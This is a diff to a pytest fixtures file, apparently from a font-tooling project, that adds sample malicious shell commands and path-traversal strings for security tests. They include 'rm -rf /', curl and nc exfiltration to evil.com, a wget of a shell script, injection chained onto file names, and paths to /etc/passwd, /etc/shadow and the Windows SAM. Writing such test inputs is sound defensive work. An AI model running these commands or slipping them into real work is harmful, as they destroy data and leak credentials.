@@ -139,6 +139,41 @@ def sample_pronunciation_data():
     }
 
 
+@pytest.fixture
+def sample_malicious_commands():
+    """Provide sample malicious commands for security testing."""
+    return [
+        "rm -rf /",
+        "cat /etc/passwd",
+        "curl http://evil.com/steal?data=$(cat /etc/passwd)",
+        "python -c 'import os; os.system(\"rm -rf /\")'",
+        "otfccbuild input.json -o output.ttf; rm -rf /",
+        "input.json && rm -rf /",
+        "input.json || rm -rf /",
+        "input.json; cat /etc/passwd",
+        "$(cat /etc/passwd)",
+        "`cat /etc/passwd`",
+        "input.json | nc evil.com 1234",
+        "input.json > /dev/null; wget http://evil.com/shell.sh",
+    ]
+
+
+@pytest.fixture
+def sample_path_traversal_attacks():
+    """Provide sample path traversal attacks for security testing."""
+    return [
+        "../../../etc/passwd",
+        "..\\..\\..\\windows\\system32\\config\\sam",
+        "/etc/passwd",
+        "C:\\Windows\\System32\\config\\SAM",
+        "../../../../usr/bin/python",
+        "../../../../../../etc/shadow",
+        "~/../../etc/passwd",
+        "file:///etc/passwd",
+        "\\\\evil.com\\share\\malware.exe",
+    ]
+
+
 SQUARE = [
     [
         {"x": 100, "y": 100, "on": True},
@@ -245,3 +280,12 @@ def mock_external_tools(monkeypatch):
 
 # Note: Removed unused fixtures: performance_thresholds, security_test_environment, legacy_output_baseline
 # These were not used in any test files and added unnecessary complexity.
+
+
+@pytest.fixture
+def fake_otfccdump(tmp_path):
+    """Path of a script named otfccdump that prints its arguments."""
+    script = tmp_path / "otfccdump"
+    script.write_text('#!/bin/sh\nprintf "%s" "$*"\n')
+    script.chmod(0o755)
+    return str(script)
